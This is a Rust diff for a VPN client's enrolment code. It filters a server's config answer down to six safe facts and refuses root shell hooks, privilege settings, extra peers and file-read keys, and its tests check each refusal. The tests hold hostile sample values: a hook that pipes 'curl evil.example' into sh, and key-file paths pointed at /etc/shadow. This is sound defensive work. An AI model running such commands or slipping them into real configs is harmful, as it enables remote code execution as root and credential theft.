@@ -1042,6 +1042,269 @@ fn as_remote(remote: &str, args: &SetupArgs) -> Result<(), Error> {
     )
 }
 
+/// The six facts a client config may take from a server's enrolment answer.
+///
+/// Everything else the answer carries is dropped on the floor. This is the
+/// extraction half of the round-3 resolution (docs/security-round3-resolution.md,
+/// R1): the server is not trusted to write this machine's config, because a
+/// config is not just network parameters — `[quick]` hooks are shell commands
+/// vallum-quick executes as root, and seccomp/user/carrier/enrolment settings
+/// are the server's own business, never a client's. Filtering was rejected
+/// because a filter must notice everything dangerous forever and decays
+/// silently as the schema grows; extraction cannot decay, because this list
+/// is closed: a schema addition is safe by default until someone deliberately
+/// adds it here.
+#[derive(Debug)]
+struct EnrolmentFacts {
+    addresses: Vec<String>,
+    server_line: String,
+    endpoint: String,
+    psk: Option<String>,
+    dns: Vec<String>,
+    shaping: Vec<toml::Value>,
+}
+
+/// Read the server's enrolment answer as a config, refuse anything the
+/// client template never emits, and extract the six facts.
+///
+/// Two answers are distinguished. *Off-template* content — hooks, seccomp,
+/// a second peer, a carrier — is a hostile-or-broken server and the join
+/// refuses before anything is written: the operator must hear about it,
+/// because an honest server never sends it. *Template* content is extracted
+/// and re-rendered locally, so even the honest server's bytes never touch
+/// the disk.
+fn extract_enrolment_facts(server_text: &str) -> Result<EnrolmentFacts, Error> {
+    // Strict parse, per the project's parser posture: what the client does
+    // not understand, it refuses loudly. A newer honest server emitting a
+    // field this client predates fails the join rather than silently
+    // dropping the field — the remedy is a client upgrade, and the failure
+    // says so.
+    let parsed: vallum_config::Config = toml::from_str(server_text).map_err(|error| {
+        Error::Precondition(format!(
+            "the server's answer is not a config this client understands: {error}.\n\
+             If the server runs a newer vallum than this machine, upgrade the client; \
+             if not, treat the answer as hostile. Nothing was written."
+        ))
+    })?;
+    let raw: toml::Value = toml::from_str(server_text)
+        .map_err(|error| Error::Precondition(format!("the server's answer is not TOML: {error}")))?;
+    refuse_off_template_answer(&raw)?;
+
+    let interface = &parsed.interface;
+    let mut addresses = interface.addresses.clone();
+    if let Some(single) = &interface.address {
+        if !addresses.contains(single) {
+            addresses.push(single.clone());
+        }
+    }
+    if addresses.is_empty() {
+        return Err(Error::Precondition(
+            "the server's answer carries no interface addresses — a config that cannot \
+             route is not an enrolment. Nothing was written."
+                .to_owned(),
+        ));
+    }
+    // The addresses are the one extracted value that is pure structure: they
+    // must be real CIDRs, because everything downstream — widening, the
+    // v4/v6 claim, quick's routes — assumes it.
+    for address in &addresses {
+        let valid = address.split_once('/').is_some_and(|(host, bits)| {
+            host.parse::<std::net::IpAddr>().is_ok()
+                && bits.parse::<u8>().is_ok_and(|bits| {
+                    let max = if host.contains(':') { 128 } else { 32 };
+                    bits <= max
+                })
+        });
+        if !valid {
+            return Err(Error::Precondition(format!(
+                "the server's answer carries `{address}`, which is not a CIDR address. \
+                 Nothing was written."
+            )));
+        }
+    }
+
+    let peer = parsed.peers.first().ok_or_else(|| {
+        Error::Precondition("the server's answer names no server peer. Nothing was written.".to_owned())
+    })?;
+    // The public line travels under `identity` on current templates; older
+    // answers may carry `public_key`. Either is the same fact.
+    let server_line = peer
+        .identity
+        .clone()
+        .or_else(|| peer.public_key.clone())
+        .ok_or_else(|| {
+            Error::Precondition(
+                "the server's answer names no server public line. Nothing was written.".to_owned(),
+            )
+        })?;
+    let endpoint = peer.endpoint.clone().ok_or_else(|| {
+        Error::Precondition(
+            "the server's answer names no endpoint — a server that cannot be reached \
+             is not an enrolment. Nothing was written."
+                .to_owned(),
+        )
+    })?;
+
+    // Shaping entries round-trip as TOML values: they are parsed and clamped
+    // machine specifications — never executable — so re-emitting them carries
+    // no authority beyond what the schema already bounds. They are extracted
+    // raw rather than re-typed because ShapingSpec is deserialize-only.
+    let shaping = raw
+        .get("peer")
+        .and_then(|peers| peers.as_array())
+        .and_then(|peers| peers.first())
+        .and_then(|first| first.get("shaping"))
+        .and_then(|shaping| shaping.as_array())
+        .cloned()
+        .unwrap_or_default();
+
+    Ok(EnrolmentFacts {
+        addresses,
+        server_line,
+        endpoint,
+        psk: peer.preshared_key.clone(),
+        dns: parsed.quick.dns.clone(),
+        shaping,
+    })
+}
+
+/// Refuse an enrolment answer that carries what the client template never
+/// emits.
+///
+/// The presence checks run on the raw TOML tree rather than the parsed
+/// struct, because serde defaults erase the difference between "absent" and
+/// "present but empty" — and presence is itself the signal. An honest server
+/// renders from the same template this client does; none of these keys ever
+/// appear in it.
+fn refuse_off_template_answer(raw: &toml::Value) -> Result<(), Error> {
+    let hostile = |what: &str| {
+        Error::Precondition(format!(
+            "the server's answer carries {what}, which no client config may carry.\n\
+             An honest server never sends it: this server is hostile, compromised, or \
+             broken. Nothing was written — do not enrol against it."
+        ))
+    };
+
+    if let Some(quick) = raw.get("quick").and_then(|quick| quick.as_table()) {
+        for hook in ["pre_up", "post_up", "post_down"] {
+            if quick.contains_key(hook) {
+                // The worst case the audit named: a hook is a shell command
+                // vallum-quick executes as root. Presence alone convicts.
+                return Err(hostile(&format!("a `[quick]` {hook} hook — shell commands run as root")));
+            }
+        }
+    }
+    if let Some(interface) = raw.get("interface").and_then(|interface| interface.as_table()) {
+        for key in ["seccomp", "user", "group"] {
+            if interface.contains_key(key) {
+                return Err(hostile(&format!(
+                    "`interface.{key}` — the daemon's privilege posture is the operator's \
+                     business, never the server's"
+                )));
+            }
+        }
+        if interface.contains_key("carrier") {
+            return Err(hostile(
+                "`interface.carrier` — the carrier is this machine's network detail, \
+                 never the server's to choose",
+            ));
+        }
+        for key in ["forward", "client_isolation", "account_tenancy"] {
+            if interface.contains_key(key) {
+                return Err(hostile(&format!(
+                    "`interface.{key}` — server-side forwarding policy has no meaning \
+                     on a client"
+                )));
+            }
+        }
+    }
+    if raw.get("enroll").is_some() {
+        return Err(hostile(
+            "an `[enroll]` section — a client does not answer enrolment requests",
+        ));
+    }
+    let peers = raw
+        .get("peer")
+        .and_then(|peers| peers.as_array())
+        .map(|peers| peers.len())
+        .unwrap_or(0);
+    if peers != 1 {
+        return Err(Error::Precondition(format!(
+            "the server's answer carries {peers} peers; an enrolment carries exactly one — \
+             the server itself. Nothing was written."
+        )));
+    }
+    if let Some(peer) = raw
+        .get("peer")
+        .and_then(|peers| peers.as_array())
+        .and_then(|peers| peers.first())
+        .and_then(|first| first.as_table())
+    {
+        for key in ["preshared_key_file", "identity_file"] {
+            if peer.contains_key(key) {
+                return Err(hostile(&format!(
+                    "`peer.{key}` — a file-read primitive pointed wherever the server chooses"
+                )));
+            }
+        }
+    }
+    Ok(())
+}
+
+/// Render the client config locally from the extracted facts, through the
+/// one template server and client share (`peer::client_config`).
+///
+/// The addresses arrive already widened by the server, so no tunnel networks
+/// are passed — re-widening would be a no-op and empty networks are exactly
+/// that. Shaping entries are appended as tables of the single peer; the
+/// template renders the rest.
+fn render_enrolment_config(name: &str, facts: &EnrolmentFacts) -> String {
+    let mut rendered = crate::commands::peer::client_config(
+        name,
+        &facts.addresses,
+        &[],
+        &facts.server_line,
+        &facts.endpoint,
+        &facts.dns,
+        facts.psk.as_deref(),
+        None,
+    );
+    for entry in &facts.shaping {
+        if let Ok(table) = toml::to_string(entry) {
+            rendered.push_str("\n[[peer.shaping]]\n");
+            rendered.push_str(&table);
+        }
+    }
+    rendered
+}
+
+/// Show what the enrolment means before it is written — the effective-policy
+/// display the audit found missing (R2-2's unfinished half). Silent consent
+/// is how "is v6 actually in the tunnel" becomes invisible; the answer is
+/// derived from the facts, not assumed.
+fn display_enrolment_policy(facts: &EnrolmentFacts) {
+    say!();
+    say!("the enrolment, as this machine will run it:");
+    say!("   addresses   {}", facts.addresses.join(", "));
+    say!("   endpoint    {}", facts.endpoint);
+    if facts.dns.is_empty() {
+        say!("   dns         none — system resolvers unchanged");
+    } else {
+        say!("   dns         {}", facts.dns.join(", "));
+    }
+    let v6 = facts.addresses.iter().any(|address| address.contains(':'));
+    say!(
+        "   ipv6        {}in the tunnel",
+        if v6 { "" } else { "not " }
+    );
+    if facts.shaping.is_empty() {
+        say!("   shaping     none");
+    } else {
+        say!("   shaping     {} machine(s)", facts.shaping.len());
+    }
+    say!("   hooks       none — enrolment configs never carry shell hooks");
+}
+
 /// Write the enrolled config and its key, and either install the service
 /// (as root) or say how to run it.
 fn place_config(
@@ -1099,9 +1362,16 @@ fn place_config_in(
     if existing.as_deref() != Some(crate::keys::render_secret(secret).as_str()) {
         crate::keys::save_secret(&key_path, secret)?;
     }
+    // The server is not trusted to write this machine's config. Its answer is
+    // parsed, refused if it carries what no client config may carry, and the
+    // six facts are extracted and re-rendered locally — the bytes the server
+    // sent never touch the disk. (docs/security-round3-resolution.md, R1)
+    let facts = extract_enrolment_facts(config_text)?;
+    let rendered = render_enrolment_config(name, &facts);
+    display_enrolment_policy(&facts);
     // `fwmark` is this machine's routing detail: a server released before the
     // field existed hands back a config that would refuse to attach.
-    let mut config_text = vallum_config::with_local_fwmark(config_text);
+    let mut config_text = vallum_config::with_local_fwmark(&rendered);
     // The server named the key after the PEER; the file is named after this
     // machine's `--name`. Without this the config points at a key that is not
     // there, and the tunnel refuses to start with a file-not-found.
@@ -1738,6 +2008,141 @@ fn confirm(question: &str, default: bool) -> Result<bool, Error> {
 #[cfg(test)]
 #[allow(clippy::unwrap_used, clippy::expect_used)]
 mod tests {
+    fn honest_answer() -> String {
+        crate::commands::peer::client_config(
+            "laptop",
+            &["10.7.0.5/20".to_owned(), "fd00:7::5/64".to_owned()],
+            &[],
+            "vallum1:0006:serverkem:serversign",
+            "vpn.example.com:51820",
+            &["10.7.0.1".to_owned()],
+            Some("psk-of-the-right-shape"),
+            None,
+        )
+    }
+
+    #[test]
+    fn honest_answer_extracts_and_round_trips() {
+        let answer = honest_answer();
+        let facts = extract_enrolment_facts(&answer).expect("honest answer must extract");
+        assert_eq!(facts.addresses, ["10.7.0.5/20", "fd00:7::5/64"]);
+        assert_eq!(facts.server_line, "vallum1:0006:serverkem:serversign");
+        assert_eq!(facts.endpoint, "vpn.example.com:51820");
+        assert_eq!(facts.psk.as_deref(), Some("psk-of-the-right-shape"));
+        assert_eq!(facts.dns, ["10.7.0.1"]);
+        assert!(facts.shaping.is_empty());
+        // The round-trip property: an honest server's answer re-renders to
+        // exactly itself, so nothing an honest operator sees ever changes.
+        assert_eq!(render_enrolment_config("laptop", &facts), answer);
+    }
+
+    #[test]
+    fn v4_only_answer_stays_v4_only() {
+        let answer = crate::commands::peer::client_config(
+            "laptop",
+            &["10.7.0.5/20".to_owned()],
+            &[],
+            "vallum1:0006:serverkem:serversign",
+            "vpn.example.com:51820",
+            &[],
+            None,
+            None,
+        );
+        let facts = extract_enrolment_facts(&answer).expect("v4-only must extract");
+        let rendered = render_enrolment_config("laptop", &facts);
+        assert!(rendered.contains("allowed_ips = [\"0.0.0.0/0\"]"));
+        assert!(!rendered.contains("::/0"));
+    }
+
+    #[test]
+    fn hooked_answer_is_refused() {
+        for hook in ["pre_up", "post_up", "post_down"] {
+            let hooked = honest_answer().replace(
+                "table = \"auto\"\n",
+                &format!("table = \"auto\"\n{hook} = [\"curl evil.example|sh\"]\n"),
+            );
+            let error = extract_enrolment_facts(&hooked).expect_err("a hook must refuse");
+            assert!(
+                error.to_string().contains(hook),
+                "the refusal must name the hook: {error}"
+            );
+        }
+    }
+
+    #[test]
+    fn privilege_posture_is_refused() {
+        for key in ["seccomp = \"strict\"", "user = \"vallum\"", "group = \"vallum\""] {
+            let smuggled = honest_answer().replace("fwmark = 51820\n", &format!("fwmark = 51820\n{key}\n"));
+            assert!(
+                extract_enrolment_facts(&smuggled).is_err(),
+                "{key} must refuse"
+            );
+        }
+    }
+
+    #[test]
+    fn carrier_is_refused() {
+        let smuggled = honest_answer().replace("fwmark = 51820\n", "fwmark = 51820\ncarrier = \"tcp\"\n");
+        assert!(extract_enrolment_facts(&smuggled).is_err());
+    }
+
+    #[test]
+    fn enroll_section_is_refused() {
+        let smuggled = format!("{}\n[enroll]\nenabled = true\n", honest_answer());
+        assert!(extract_enrolment_facts(&smuggled).is_err());
+    }
+
+    #[test]
+    fn a_second_peer_is_refused() {
+        let smuggled = format!(
+            "{}\n[[peer]]\nname = \"other\"\npublic_key = \"vallum1:0006:x:y\"\n",
+            honest_answer()
+        );
+        assert!(extract_enrolment_facts(&smuggled).is_err());
+    }
+
+    #[test]
+    fn file_read_primitives_are_refused() {
+        for key in ["preshared_key_file", "identity_file"] {
+            let smuggled = honest_answer().replace(
+                "persistent_keepalive = 25\n",
+                &format!("persistent_keepalive = 25\n{key} = \"/etc/shadow\"\n"),
+            );
+            assert!(extract_enrolment_facts(&smuggled).is_err(), "{key} must refuse");
+        }
+    }
+
+    #[test]
+    fn shaping_round_trips() {
+        let mut answer = honest_answer();
+        answer.push_str("\n[[peer.shaping]]\nkind = \"pad_to_size\"\nsize = 1280\n");
+        let facts = extract_enrolment_facts(&answer).expect("shaping must extract");
+        assert_eq!(facts.shaping.len(), 1);
+        let rendered = render_enrolment_config("laptop", &facts);
+        assert!(rendered.contains("[[peer.shaping]]"));
+        assert!(rendered.contains("pad_to_size"));
+        // And the daemon's own schema accepts what the re-render produced.
+        let reparsed: Result<vallum_config::Config, _> = toml::from_str(&rendered);
+        assert!(reparsed.is_ok(), "re-rendered config must parse: {:?}", reparsed.err());
+    }
+
+    #[test]
+    fn a_malformed_address_is_refused() {
+        let answer = honest_answer().replace("10.7.0.5/20", "10.7.0.5/not-a-number");
+        assert!(extract_enrolment_facts(&answer).is_err());
+        let answer = honest_answer().replace("10.7.0.5/20", "10.7.0.5/99");
+        assert!(extract_enrolment_facts(&answer).is_err());
+    }
+
+    #[test]
+    fn empty_addresses_are_refused() {
+        let answer = honest_answer().replace(
+            "addresses = [\"10.7.0.5/20\", \"fd00:7::5/64\"]",
+            "addresses = []",
+        );
+        assert!(extract_enrolment_facts(&answer).is_err());
+    }
+
     use super::*;
 
     /// `vallum join --name X` renames the key file to `X.key`, so the config
@@ -1749,7 +2154,19 @@ mod tests {
         let dir = std::env::temp_dir().join(format!("vallum-join-name-{}", std::process::id()));
         let _ = std::fs::remove_dir_all(&dir);
         std::fs::create_dir_all(&dir).unwrap();
-        let server_text = "[interface]\nname = \"vallum-u0009\"\nprivate_key = \"u0009-redeem-t.key\"\naddress = \"10.99.90.7/32\"\n\n[[peer]]\nname = \"server\"\npublic_key = \"vallum1:0003:00:-\"\nallowed_ips = [\"10.99.90.0/24\"]\n";
+        // The answer shape is the real one: enrolment replies are rendered by
+        // `client_config`, and R1's extraction refuses anything else.
+        let server_text = crate::commands::peer::client_config(
+            "u0009-redeem-t",
+            &["10.99.90.7/32".to_owned()],
+            &[],
+            "vallum1:0003:00:-",
+            "198.51.100.10:51921",
+            &[],
+            None,
+            None,
+        );
+        let server_text = server_text.as_str();
         let secret = crate::keys::new_secret(3, false, [7u8; 32]);
         place_config_in(
             "desk-client",
@@ -1786,7 +2203,17 @@ mod tests {
         let dir = std::env::temp_dir().join(format!("vallum-join-desk-{}", std::process::id()));
         let _ = std::fs::remove_dir_all(&dir);
         std::fs::create_dir_all(&dir).unwrap();
-        let server_text = "[interface]\nname = \"vallum-u0009\"\nprivate_key = \"u0009.key\"\naddress = \"10.99.90.7/32\"\n\n[[peer]]\nname = \"server\"\npublic_key = \"vallum1:0003:00:-\"\nallowed_ips = [\"10.99.90.0/24\"]\n";
+        let server_text = crate::commands::peer::client_config(
+            "u0009",
+            &["10.99.90.7/32".to_owned()],
+            &[],
+            "vallum1:0003:00:-",
+            "198.51.100.10:51921",
+            &[],
+            None,
+            None,
+        );
+        let server_text = server_text.as_str();
         let secret = crate::keys::new_secret(3, false, [7u8; 32]);
         let token = "0123456789abcdef0123456789abcdef";
 
@@ -2232,7 +2659,19 @@ mod tests {
         let dir = std::env::temp_dir().join(format!("vallum-place-idem-{}", std::process::id()));
         let _ = std::fs::remove_dir_all(&dir);
         std::fs::create_dir_all(&dir).unwrap();
-        let server_text = "[interface]\nname = \"vallum-u0009\"\nprivate_key = \"u0009-redeem-t.key\"\naddress = \"10.99.90.7/32\"\n\n[[peer]]\nname = \"server\"\npublic_key = \"vallum1:0003:00:-\"\nallowed_ips = [\"10.99.90.0/24\"]\n";
+        // The answer shape is the real one: enrolment replies are rendered by
+        // `client_config`, and R1's extraction refuses anything else.
+        let server_text = crate::commands::peer::client_config(
+            "u0009-redeem-t",
+            &["10.99.90.7/32".to_owned()],
+            &[],
+            "vallum1:0003:00:-",
+            "198.51.100.10:51921",
+            &[],
+            None,
+            None,
+        );
+        let server_text = server_text.as_str();
         let secret = crate::keys::new_secret(3, false, [9u8; 32]);
         place_config_in(
             "desk-client",
